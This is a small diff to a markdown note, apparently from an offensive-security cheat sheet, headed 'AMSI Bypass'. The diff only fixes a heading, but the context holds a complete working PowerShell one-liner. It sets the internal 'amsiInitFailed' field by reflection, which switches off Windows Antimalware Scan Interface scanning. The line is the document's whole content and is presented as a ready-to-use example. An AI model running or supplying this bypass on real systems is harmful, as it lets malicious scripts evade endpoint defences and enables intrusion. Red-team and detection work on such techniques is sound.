@@ -1,6 +1,6 @@
 # AMSI Bypass 
 
-### ## ‘Plain’ AMSI bypass example:
+### ‘Plain’ AMSI bypass example:
 ```
 [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
 
